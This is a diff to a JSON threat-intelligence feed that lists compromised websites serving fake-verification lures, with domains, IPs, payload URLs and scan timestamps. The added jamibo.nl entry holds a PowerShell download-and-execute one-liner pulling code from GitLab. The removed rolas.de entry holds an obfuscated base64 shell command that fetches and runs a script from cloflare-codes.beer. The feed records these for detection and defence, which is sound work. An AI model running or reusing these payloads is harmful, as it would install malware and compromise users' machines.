@@ -1,5 +1,27 @@
 [
   {
+    "UrlDomain": "jamibo.nl",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "193.141.3.67"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxhyy3vy028j0oml8y0tif1l",
+    "ScannedAt": "2026-12-10T19:47:30.098000+00:00"
+  },
+  {
     "UrlDomain": "deliverysantaelena.com",
     "DeliveryUrl": [
       "fastly.jsdelivr.net"
@@ -8108,20 +8130,5 @@
     ],
     "ReportId": "cmxf6cmro00u90oml15w2l5wl",
     "ScannedAt": "2026-12-08T20:51:26.714000+00:00"
-  },
-  {
-    "UrlDomain": "www.rolas.de",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "217.160.0.64"
-    ],
-    "Related": [],
-    "Payload": "_b60b=0fc4dffed1;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC83NzMyZDc2MmJjNzkxZDkxNTZlYzA1MTA0NWMzMTcwN2Y2MjljYzc3ZTY3N2ZiYjlhOThmZWMyZTlkN2Q2OTdjJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxf3xvh900n40omld9fd4zdn",
-    "ScannedAt": "2026-12-08T19:43:58.900000+00:00"
   }
 ]
